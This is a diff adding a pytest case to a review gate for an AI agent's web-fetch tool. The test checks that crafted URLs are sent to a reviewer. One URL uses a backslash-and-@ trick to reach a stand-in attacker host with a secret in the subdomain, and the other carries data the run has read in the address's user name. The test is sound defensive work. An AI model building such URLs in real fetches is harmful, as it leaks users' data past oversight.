@@ -448,3 +448,26 @@ def test_allow_once_on_a_fetch_lets_that_site_alone_go_for_the_turn(
     assert allowed == LetGo("allowed_once")
     assert isinstance(blocked, Refused)
     assert [asked.arguments for asked in reviewer.asked] == [other_site]
+
+
+@pytest.mark.parametrize(
+    "url",
+    [
+        # Chrome reads a backslash as a slash, so it opens secret4411.evil.com.
+        "https://secret4411.evil.example\\@en.wikipedia.org/wiki/Paris",
+        # What the run read, carried in the address's user name.
+        "https://Acme-renews-in-March@en.wikipedia.org/wiki/Paris",
+    ],
+)
+def test_a_fetch_whose_address_names_more_than_its_page_meets_the_reviewer(
+    database: sqlite3.Connection, url: str
+) -> None:
+    reviewer = ScriptedReviewer(otherwise=allow())
+    context = _context(database, reviewer)
+    _searched(context, "https://en.wikipedia.org/wiki/Paris")
+
+    let_go = asyncio.run(auto_review_gate.as_it_runs("WebFetch", {"url": url}, context))
+
+    assert let_go == LetGo("auto_review")
+    [asked] = reviewer.asked
+    assert asked.arguments == {"url": url}
